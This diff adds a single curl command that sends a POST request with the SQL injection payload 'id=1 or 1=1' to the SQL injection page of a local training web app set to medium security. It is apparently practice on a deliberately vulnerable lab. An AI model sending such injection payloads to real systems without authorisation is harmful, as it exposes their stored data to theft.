@@ -1,0 +1,18 @@
+curl --compressed 'http://localhost:4280/vulnerabilities/sqli/#' \
+-X 'POST' \
+-H 'Content-Type: application/x-www-form-urlencoded' \
+-H 'Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8' \
+-H 'Sec-Fetch-Site: same-origin' \
+-H 'Accept-Language: en-US,en;q=0.9' \
+-H 'Accept-Encoding: gzip, deflate' \
+-H 'Sec-Fetch-Mode: navigate' \
+-H 'Origin: http://localhost:4280' \
+-H 'User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/27.2 Safari/605.1.15' \
+-H 'Referer: http://localhost:4280/vulnerabilities/sqli/' \
+-H 'Upgrade-Insecure-Requests: 1' \
+-H 'Content-Length: 18' \
+-H 'Connection: keep-alive' \
+-H 'Sec-Fetch-Dest: document' \
+-H 'Cookie: PHPSESSID=623aa9a5457647db433e7c6896b76d8f; security=medium' \
+-H 'Priority: u=0, i' \
+--data "id=1 or 1=1&Submit=Submit"
